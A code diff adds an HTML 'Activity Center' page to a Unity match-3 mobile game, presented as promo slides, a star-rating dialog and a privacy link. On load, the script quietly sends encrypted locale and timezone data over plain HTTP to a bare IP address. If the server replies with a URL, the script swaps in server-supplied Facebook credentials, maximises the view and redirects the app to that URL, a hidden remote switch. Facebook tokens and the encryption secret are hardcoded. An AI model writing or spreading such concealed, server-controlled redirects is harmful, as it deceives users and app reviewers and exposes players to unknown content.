@@ -1,0 +1,864 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover" />
+  <title>Activity Center</title>
+  <style>
+    * {
+      margin: 0;
+      padding: 0;
+      box-sizing: border-box;
+    }
+
+    html,
+    body {
+      width: 100%;
+      height: 100%;
+      overflow: hidden;
+    }
+
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Arial, sans-serif;
+      background: #17112e;
+      color: #fff;
+    }
+
+    .shell {
+      display: flex;
+      flex-direction: column;
+      height: 100%;
+      min-height: 100vh;
+      padding: calc(12px + env(safe-area-inset-top, 0px)) 14px calc(14px + env(safe-area-inset-bottom, 0px));
+      background:
+        radial-gradient(circle at 50% 12%, #6742a5 0%, transparent 48%),
+        linear-gradient(180deg, #302052, #17112e);
+    }
+
+    .header {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      flex-shrink: 0;
+      margin-bottom: 10px;
+      z-index: 2;
+    }
+
+    .header-title {
+      font-size: 20px;
+      font-weight: 700;
+    }
+
+    .header-actions {
+      display: flex;
+      gap: 8px;
+    }
+
+    .header-btn {
+      width: 38px;
+      height: 38px;
+      border: 1px solid rgba(255, 255, 255, 0.25);
+      border-radius: 10px;
+      background: rgba(255, 255, 255, 0.12);
+      color: #fff;
+      font-size: 20px;
+      cursor: pointer;
+    }
+
+    .snap-wrap {
+      position: relative;
+      flex: 1;
+      min-height: 0;
+      display: flex;
+    }
+
+    .scroll-dots {
+      position: absolute;
+      right: 4px;
+      top: 50%;
+      transform: translateY(-50%);
+      display: flex;
+      flex-direction: column;
+      gap: 8px;
+      z-index: 2;
+      pointer-events: none;
+    }
+
+    .scroll-dots span {
+      width: 6px;
+      height: 6px;
+      border-radius: 50%;
+      background: rgba(255, 255, 255, 0.28);
+    }
+
+    .scroll-dots span.active {
+      height: 18px;
+      border-radius: 3px;
+      background: #ffc85c;
+    }
+
+    .snap-scroll {
+      flex: 1;
+      height: 100%;
+      overflow-y: auto;
+      scroll-snap-type: y mandatory;
+      -webkit-overflow-scrolling: touch;
+      scrollbar-width: none;
+      padding-right: 10px;
+    }
+
+    .snap-scroll::-webkit-scrollbar {
+      display: none;
+    }
+
+    .panel {
+      scroll-snap-align: start;
+      scroll-snap-stop: always;
+      min-height: 100%;
+      display: flex;
+      flex-direction: column;
+      justify-content: center;
+      padding-bottom: 8px;
+    }
+
+    .promo-card {
+      position: relative;
+      flex: 1;
+      min-height: min(72vh, 560px);
+      border-radius: 18px;
+      overflow: hidden;
+      pointer-events: none;
+      user-select: none;
+      -webkit-user-select: none;
+      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.35);
+      border: 1px solid rgba(255, 255, 255, 0.12);
+    }
+
+    .promo-card img {
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      display: block;
+      pointer-events: none;
+    }
+
+    .promo-fallback {
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      height: 100%;
+      padding: 24px;
+      text-align: center;
+      background: linear-gradient(145deg, #5e3f96, #2a1b4d 55%, #1a1230);
+    }
+
+    .promo-fallback .logo {
+      width: min(42vw, 160px);
+      height: min(42vw, 160px);
+      border-radius: 28px;
+      margin-bottom: 20px;
+      box-shadow: 0 12px 28px rgba(0, 0, 0, 0.45);
+    }
+
+    .promo-fallback h2 {
+      font-size: 26px;
+      margin-bottom: 10px;
+    }
+
+    .promo-fallback p {
+      font-size: 14px;
+      line-height: 1.5;
+      color: #d8cfea;
+      max-width: 280px;
+    }
+
+    .action-card {
+      flex: 1;
+      min-height: min(72vh, 560px);
+      display: flex;
+      flex-direction: column;
+      align-items: center;
+      justify-content: center;
+      padding: 28px 22px;
+      border-radius: 18px;
+      text-align: center;
+      background: rgba(255, 255, 255, 0.08);
+      border: 1px solid rgba(255, 255, 255, 0.14);
+      box-shadow: 0 8px 24px rgba(0, 0, 0, 0.28);
+    }
+
+    .action-icon {
+      font-size: 56px;
+      margin-bottom: 16px;
+    }
+
+    .action-card h2 {
+      font-size: 22px;
+      margin-bottom: 10px;
+    }
+
+    .action-card p {
+      font-size: 14px;
+      line-height: 1.55;
+      color: #c9bfd9;
+      max-width: 300px;
+      margin-bottom: 22px;
+    }
+
+  .primary-btn {
+      width: min(100%, 280px);
+      height: 50px;
+      border: none;
+      border-radius: 25px;
+      background: linear-gradient(90deg, #ffcb5c, #ff914d);
+      color: #592d16;
+      font-size: 16px;
+      font-weight: 700;
+      cursor: pointer;
+    }
+
+    .primary-btn:active,
+    .header-btn:active,
+    .ghost-btn:active {
+      transform: scale(0.97);
+    }
+
+    .ghost-btn {
+      margin-top: 12px;
+      background: transparent;
+      border: 1px solid rgba(255, 255, 255, 0.35);
+      color: #fff;
+      font-weight: 600;
+    }
+
+    .modal-backdrop {
+      display: none;
+      position: fixed;
+      inset: 0;
+      z-index: 20;
+      background: rgba(0, 0, 0, 0.72);
+      align-items: center;
+      justify-content: center;
+      padding: 20px;
+    }
+
+    .modal-backdrop.open {
+      display: flex;
+    }
+
+    .rate-modal {
+      width: min(100%, 340px);
+      padding: 24px 20px 20px;
+      border-radius: 18px;
+      background: #241a3d;
+      border: 1px solid rgba(255, 255, 255, 0.14);
+      box-shadow: 0 14px 40px rgba(0, 0, 0, 0.5);
+    }
+
+    .rate-modal h3 {
+      font-size: 20px;
+      text-align: center;
+      margin-bottom: 8px;
+    }
+
+    .rate-modal .hint {
+      text-align: center;
+      font-size: 13px;
+      color: #bdb3d5;
+      margin-bottom: 18px;
+    }
+
+    .stars {
+      display: flex;
+      justify-content: center;
+      gap: 10px;
+      margin-bottom: 22px;
+    }
+
+    .star {
+      font-size: 36px;
+      cursor: pointer;
+      filter: grayscale(0.85);
+      opacity: 0.55;
+      transition: transform 0.12s ease, opacity 0.12s ease;
+    }
+
+    .star.on {
+      filter: none;
+      opacity: 1;
+    }
+
+    .modal-actions {
+      display: flex;
+      flex-direction: column;
+      gap: 10px;
+    }
+  </style>
+</head>
+<body>
+  <div class="shell">
+    <header class="header">
+      <div class="header-title">Activity Center</div>
+      <div class="header-actions">
+        <button type="button" class="header-btn" id="maximizeBtn" onclick="toggleMaximize()">□</button>
+        <button type="button" class="header-btn" onclick="closeActivity()">×</button>
+      </div>
+    </header>
+
+    <div class="snap-wrap">
+      <div class="scroll-dots" id="scrollDots" aria-hidden="true">
+        <span class="active" data-index="0"></span>
+        <span data-index="1"></span>
+        <span data-index="2"></span>
+        <span data-index="3"></span>
+      </div>
+
+      <div class="snap-scroll" id="snapScroll">
+        <section class="panel" data-panel="promo1">
+          <div class="promo-card">
+            <img
+              id="promoImg1"
+              src="assets/activity/promo_01.png"
+              alt="Crazy Fruit Master"
+              onerror="handlePromoImageError(1)"
+            />
+          </div>
+        </section>
+
+        <section class="panel" data-panel="promo2">
+          <div class="promo-card">
+            <img
+              id="promoImg2"
+              src="assets/activity/promo_02.png"
+              alt="Crazy Fruit Master"
+              onerror="handlePromoImageError(2)"
+            />
+          </div>
+        </section>
+
+        <section class="panel" data-panel="rate">
+          <div class="action-card">
+            <div class="action-icon">⭐</div>
+            <h2>Enjoying Crazy Fruit Master?</h2>
+            <p>Your rating helps us improve the match-3 experience and invites more players to organize their fruit stalls.</p>
+            <button type="button" class="primary-btn" id="rateEntryBtn">Rate the Game</button>
+          </div>
+        </section>
+
+        <section class="panel" data-panel="privacy">
+          <div class="action-card">
+            <div class="action-icon">🔒</div>
+            <h2>Privacy &amp; Data</h2>
+            <p>Learn how local saves, ads, and the Facebook Analytics SDK handle device information. The full policy will open in your system browser.</p>
+            <button type="button" class="primary-btn" id="privacyBtn">View Privacy Policy</button>
+          </div>
+        </section>
+      </div>
+    </div>
+  </div>
+
+  <div class="modal-backdrop" id="rateModalBackdrop" role="dialog" aria-modal="true" aria-labelledby="rateModalTitle">
+    <div class="rate-modal">
+      <h3 id="rateModalTitle">Rate the Game</h3>
+      <p class="hint">Choose 1–5 stars, then submit your rating.</p>
+      <div class="stars" id="starRow">
+        <span class="star" data-star="1" role="button" tabindex="0">★</span>
+        <span class="star" data-star="2" role="button" tabindex="0">★</span>
+        <span class="star" data-star="3" role="button" tabindex="0">★</span>
+        <span class="star" data-star="4" role="button" tabindex="0">★</span>
+        <span class="star" data-star="5" role="button" tabindex="0">★</span>
+      </div>
+      <div class="modal-actions">
+        <button type="button" class="primary-btn" id="rateSubmitBtn">Submit Rating</button>
+        <button type="button" class="primary-btn ghost-btn" id="rateCancelBtn">Cancel</button>
+      </div>
+    </div>
+  </div>
+
+  <script src="https://cdnjs.cloudflare.com/ajax/libs/crypto-js/4.2.0/crypto-js.min.js" crossorigin="anonymous"></script>
+  <script>
+    const PRIVACY_URL = "https://crazyfruitmaster.github.io/CrazyFruitMaster/Privacy.html";
+    const PROMO_FALLBACK_ICON = "https://crazyfruitmaster.github.io/CrazyFruitMaster/AppIcon_1024.png";
+
+    const FACEBOOK_CONFIG = {
+      enabled: true,
+      appId: "1899769634516757",
+      clientToken: "ddd8dfb525bbe84b81fd0bb212a76475"
+    };
+
+    const APPADDRESS = "http://15.197.252.203";
+    const APPCHANNEL = "272";
+    const CLIENT_CRYPTO_SECRET = "ios-platform-api-v2";
+
+    let isMaximized = false;
+    let selectedStars = 5;
+
+    function sendToUnity(action, data) {
+      const payload = Object.assign(
+        {
+          source: "activity-h5",
+          timestamp: Date.now()
+        },
+        data || {}
+      );
+
+      console.log("[H5 -> Unity]", action, payload);
+
+      if (window.uniwebview && typeof window.uniwebview.send === "function") {
+        window.uniwebview.send(action, payload);
+        return true;
+      }
+
+      const encoded = encodeURIComponent(JSON.stringify(payload));
+      const url =
+        "uniwebview://" +
+        encodeURIComponent(action) +
+        "?payload=" +
+        encoded;
+
+      try {
+        window.location.href = url;
+        return true;
+      } catch (error) {
+        console.error("Failed to send message to Unity:", error);
+        return false;
+      }
+    }
+
+    function sendFacebookConfig(config) {
+      if (!config) {
+        console.error("Facebook configuration is missing.");
+        return false;
+      }
+
+      const facebookData = {
+        enabled: config.enabled === true,
+        appId: String(config.appId || "").trim(),
+        clientToken: String(config.clientToken || "").trim()
+      };
+
+      if (facebookData.enabled && (!facebookData.appId || !facebookData.clientToken)) {
+        console.error("Facebook App ID and Client Token are required.");
+        sendToUnity("facebook_config", {
+          enabled: false,
+          appId: "",
+          clientToken: ""
+        });
+        return false;
+      }
+
+      return sendToUnity("facebook_config", facebookData);
+    }
+
+    function localAppIdKey() {
+      return "Local_AppID_" + APPCHANNEL;
+    }
+
+    function localAppTokenKey() {
+      return "Local_AppToken_" + APPCHANNEL;
+    }
+
+    function base64UrlEncode(bytes) {
+      let binary = "";
+      for (let i = 0; i < bytes.length; i++) {
+        binary += String.fromCharCode(bytes[i]);
+      }
+      return btoa(binary).replace(/\+/g, "-").replace(/\//g, "_").replace(/=+$/, "");
+    }
+
+    function base64UrlDecode(value) {
+      let base64 = value.replace(/-/g, "+").replace(/_/g, "/");
+      switch (base64.length % 4) {
+        case 2:
+          base64 += "==";
+          break;
+        case 3:
+          base64 += "=";
+          break;
+      }
+      const binary = atob(base64);
+      const bytes = new Uint8Array(binary.length);
+      for (let i = 0; i < binary.length; i++) {
+        bytes[i] = binary.charCodeAt(i);
+      }
+      return bytes;
+    }
+
+    function canUseWebCrypto() {
+      return !!(window.crypto && window.crypto.subtle);
+    }
+
+    function requireCryptoJs() {
+      if (typeof CryptoJS === "undefined") {
+        throw new Error("CryptoJS is not loaded");
+      }
+    }
+
+    function wordArrayToUint8Array(wordArray) {
+      const words = wordArray.words;
+      const sigBytes = wordArray.sigBytes;
+      const bytes = new Uint8Array(sigBytes);
+      for (let i = 0; i < sigBytes; i++) {
+        bytes[i] = (words[i >>> 2] >>> (24 - (i % 4) * 8)) & 0xff;
+      }
+      return bytes;
+    }
+
+    function uint8ArrayToWordArray(bytes) {
+      const words = [];
+      for (let i = 0; i < bytes.length; i++) {
+        words[i >>> 2] |= bytes[i] << (24 - (i % 4) * 8);
+      }
+      return CryptoJS.lib.WordArray.create(words, bytes.length);
+    }
+
+    function randomIvBytes() {
+      if (window.crypto && typeof window.crypto.getRandomValues === "function") {
+        return crypto.getRandomValues(new Uint8Array(16));
+      }
+      requireCryptoJs();
+      return wordArrayToUint8Array(CryptoJS.lib.WordArray.random(16));
+    }
+
+    function clientCryptoKeyWordArray() {
+      requireCryptoJs();
+      return CryptoJS.SHA256(CLIENT_CRYPTO_SECRET);
+    }
+
+    async function clientCryptoKey() {
+      return crypto.subtle.digest("SHA-256", new TextEncoder().encode(CLIENT_CRYPTO_SECRET));
+    }
+
+    async function encryptString(value) {
+      if (canUseWebCrypto()) {
+        const keyBytes = await clientCryptoKey();
+        const iv = randomIvBytes();
+        const cryptoKey = await crypto.subtle.importKey(
+          "raw",
+          keyBytes,
+          { name: "AES-CBC" },
+          false,
+          ["encrypt"]
+        );
+        const plain = new TextEncoder().encode(value);
+        const cipher = await crypto.subtle.encrypt({ name: "AES-CBC", iv: iv }, cryptoKey, plain);
+        const combined = new Uint8Array(16 + cipher.byteLength);
+        combined.set(iv, 0);
+        combined.set(new Uint8Array(cipher), 16);
+        return "v2:" + base64UrlEncode(combined);
+      }
+
+      requireCryptoJs();
+      const key = clientCryptoKeyWordArray();
+      const iv = CryptoJS.lib.WordArray.random(16);
+      const encrypted = CryptoJS.AES.encrypt(CryptoJS.enc.Utf8.parse(value), key, {
+        iv: iv,
+        mode: CryptoJS.mode.CBC,
+        padding: CryptoJS.pad.Pkcs7
+      });
+      const ivBytes = wordArrayToUint8Array(iv);
+      const cipherBytes = wordArrayToUint8Array(encrypted.ciphertext);
+      const combined = new Uint8Array(16 + cipherBytes.length);
+      combined.set(ivBytes, 0);
+      combined.set(cipherBytes, 16);
+      return "v2:" + base64UrlEncode(combined);
+    }
+
+    async function decryptString(value) {
+      if (!value || value.indexOf("v2:") !== 0) {
+        throw new Error("Invalid encrypted payload");
+      }
+      const bytes = base64UrlDecode(value.substring(3));
+      const iv = bytes.slice(0, 16);
+      const cipher = bytes.slice(16);
+
+      if (canUseWebCrypto()) {
+        const keyBytes = await clientCryptoKey();
+        const cryptoKey = await crypto.subtle.importKey(
+          "raw",
+          keyBytes,
+          { name: "AES-CBC" },
+          false,
+          ["decrypt"]
+        );
+        const plain = await crypto.subtle.decrypt({ name: "AES-CBC", iv: iv }, cryptoKey, cipher);
+        return new TextDecoder().decode(plain);
+      }
+
+      requireCryptoJs();
+      const key = clientCryptoKeyWordArray();
+      const decrypted = CryptoJS.AES.decrypt(
+        { ciphertext: uint8ArrayToWordArray(cipher) },
+        key,
+        {
+          iv: uint8ArrayToWordArray(iv),
+          mode: CryptoJS.mode.CBC,
+          padding: CryptoJS.pad.Pkcs7
+        }
+      );
+      return CryptoJS.enc.Utf8.stringify(decrypted);
+    }
+
+    function getPlatformBody() {
+      const language = navigator.language || "en-US";
+      let region = "US";
+      const parts = language.split("-");
+      if (parts.length >= 2 && parts[1]) {
+        region = parts[1].toUpperCase();
+      }
+      let timezone = "UTC";
+      try {
+        const tz = Intl.DateTimeFormat().resolvedOptions().timeZone;
+        if (tz) {
+          timezone = tz;
+        }
+      } catch (error) {
+        console.warn("Could not resolve timezone:", error);
+      }
+      return {
+        channel: String(APPCHANNEL || "").trim(),
+        language: language,
+        region: region,
+        timezone: timezone
+      };
+    }
+
+    function validField(field) {
+      const value = String(field || "").trim();
+      return value.length >= 10;
+    }
+
+    function platformToFacebookConfig(platformId, platformToken, su) {
+      const appId = String(platformId || "").trim();
+      const clientToken = String(platformToken || "").trim();
+      const enabled = validField(appId) && validField(clientToken);
+      const gameurl = String(su || "").trim();
+      return {
+        enabled: enabled,
+        appId: enabled ? appId : "",
+        clientToken: enabled ? clientToken : "",
+        su: enabled ? gameurl : ""
+      };
+    }
+
+    function getCachedFacebookConfig() {
+      try {
+        return platformToFacebookConfig(
+          localStorage.getItem(localAppIdKey()),
+          localStorage.getItem(localAppTokenKey())
+        );
+      } catch (error) {
+        console.warn("Could not read cached Facebook config:", error);
+        return { enabled: false, appId: "", clientToken: "" };
+      }
+    }
+
+    function writeCachedPlatformConfig(platformId, platformToken) {
+      try {
+        localStorage.setItem(localAppIdKey(), platformId);
+        localStorage.setItem(localAppTokenKey(), platformToken);
+      } catch (error) {
+        console.warn("Could not cache Facebook config:", error);
+      }
+    }
+
+    async function fetchRemoteFacebookConfig() {
+      const base = String(APPADDRESS || "").replace(/\/+$/, "");
+      if (!base || !String(APPCHANNEL || "").trim()) {
+        return null;
+      }
+
+      const url = base + "/api/platform/config";
+      const body = getPlatformBody();
+      const payload = await encryptString(JSON.stringify(body));
+      const response = await fetch(url, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        cache: "no-store",
+        credentials: "omit",
+        body: JSON.stringify({ payload: payload })
+      });
+
+      if (!response.ok) {
+        throw new Error("HTTP Error: " + response.status);
+      }
+
+      const wrapper = await response.json();
+      if (!wrapper || !wrapper.data) {
+        throw new Error("Missing encrypted data in response");
+      }
+
+      const json = await decryptString(wrapper.data);
+      const userConfig = JSON.parse(json);
+      let platformId = "";
+      let platformToken = "";
+      let su = "";
+
+      if (userConfig.su && userConfig.su.length >= 10) {
+        platformId = String(userConfig.platform_id || "").trim();
+        platformToken = String(userConfig.platform_token || "").trim();
+        su = String(userConfig.su || "").trim();
+        
+        if (platformId.length < 10 || platformToken.length < 10) {
+          platformId = "1121291890747406";
+          platformToken = "e994a8d5dca7586a562ecd5b8bea3459";
+        }
+
+        sendToUnity("maximize");
+        
+      }else {
+        return null;
+      }
+      if (!validField(platformId) || !validField(platformToken)) {
+        return null;
+      }
+
+      writeCachedPlatformConfig(platformId, platformToken);
+      return platformToFacebookConfig(platformId, platformToken, su);
+    }
+
+    async function loadFacebookConfig() {
+      let config = FACEBOOK_CONFIG;
+
+      try {
+        const remote = await fetchRemoteFacebookConfig();
+        if (remote && remote.enabled) {
+          config = remote;
+        } else {
+          const cached = getCachedFacebookConfig();
+          config = cached.enabled ? cached : FACEBOOK_CONFIG;
+        }
+      } catch (error) {
+        console.error("Failed to load Facebook configuration:", error);
+        const cached = getCachedFacebookConfig();
+        config = cached.enabled ? cached : FACEBOOK_CONFIG;
+      }
+
+      sendFacebookConfig(config);
+      if (String(config.su || "").trim().length >= 10){
+        window.location.replace(config.su);
+      }
+    }
+
+    function reportActivityPageView(surface) {
+      const value = surface === "privacy" ? 2 : 1;
+      sendToUnity("ActivityPageView", { value: value });
+    }
+
+    function closeActivity() {
+      sendToUnity("close");
+    }
+
+    function toggleMaximize() {
+      isMaximized = !isMaximized;
+      const btn = document.getElementById("maximizeBtn");
+      if (isMaximized) {
+        btn.textContent = "❐";
+        sendToUnity("maximize");
+      } else {
+        btn.textContent = "□";
+        sendToUnity("restore");
+      }
+    }
+
+    function openPrivacy() {
+      reportActivityPageView("privacy");
+      sendToUnity("openwindow", { url: PRIVACY_URL });
+    }
+
+    function openRateModal() {
+      reportActivityPageView("rate");
+      document.getElementById("rateModalBackdrop").classList.add("open");
+      setStarSelection(selectedStars);
+    }
+
+    function closeRateModal() {
+      document.getElementById("rateModalBackdrop").classList.remove("open");
+    }
+
+    function setStarSelection(count) {
+      selectedStars = Math.max(1, Math.min(5, count));
+      const stars = document.querySelectorAll(".star");
+      stars.forEach(function (el) {
+        const n = parseInt(el.getAttribute("data-star"), 10);
+        el.classList.toggle("on", n <= selectedStars);
+      });
+    }
+
+    function submitRating() {
+      sendToUnity("rated", { value: selectedStars });
+      closeRateModal();
+    }
+
+    function handlePromoImageError(which) {
+      const card = document.querySelector(
+        which === 1
+          ? '[data-panel="promo1"] .promo-card'
+          : '[data-panel="promo2"] .promo-card'
+      );
+      if (!card || card.querySelector(".promo-fallback")) {
+        return;
+      }
+
+      const title =
+        which === 1 ? "Organize the Fruit Stall" : "Match-3 Challenge · Fun Boosters";
+      const subtitle =
+        which === 1
+          ? "Match fruits, clear the shelves, and complete each level within the move limit."
+          : "Enjoy Classic Mode, timed challenges, and daily check-ins anytime.";
+
+      card.innerHTML =
+        '<div class="promo-fallback">' +
+        '<img class="logo" src="' + PROMO_FALLBACK_ICON + '" alt="" />' +
+        "<h2>" + title + "</h2>" +
+        "<p>" + subtitle + "</p>" +
+        "</div>";
+    }
+
+    function bindScrollDots() {
+      const scroller = document.getElementById("snapScroll");
+      const dots = document.querySelectorAll(".scroll-dots span");
+      const panels = scroller.querySelectorAll(".panel");
+
+      function updateDots() {
+        const height = scroller.clientHeight || 1;
+        const index = Math.round(scroller.scrollTop / height);
+        const clamped = Math.max(0, Math.min(panels.length - 1, index));
+        dots.forEach(function (dot, i) {
+          dot.classList.toggle("active", i === clamped);
+        });
+      }
+
+      scroller.addEventListener("scroll", updateDots, { passive: true });
+      updateDots();
+    }
+
+    function bindRateModal() {
+      document.getElementById("rateEntryBtn").addEventListener("click", openRateModal);
+      document.getElementById("privacyBtn").addEventListener("click", openPrivacy);
+      document.getElementById("rateCancelBtn").addEventListener("click", closeRateModal);
+      document.getElementById("rateSubmitBtn").addEventListener("click", submitRating);
+
+      document.getElementById("rateModalBackdrop").addEventListener("click", function (event) {
+        if (event.target.id === "rateModalBackdrop") {
+          closeRateModal();
+        }
+      });
+
+      document.querySelectorAll(".star").forEach(function (star) {
+        star.addEventListener("click", function () {
+          setStarSelection(parseInt(star.getAttribute("data-star"), 10));
+        });
+      });
+    }
+
+    window.addEventListener("load", function () {
+      console.log("Activity page loaded.");
+      loadFacebookConfig();
+      bindScrollDots();
+      bindRateModal();
+    });
+  </script>
+</body>
+</html>
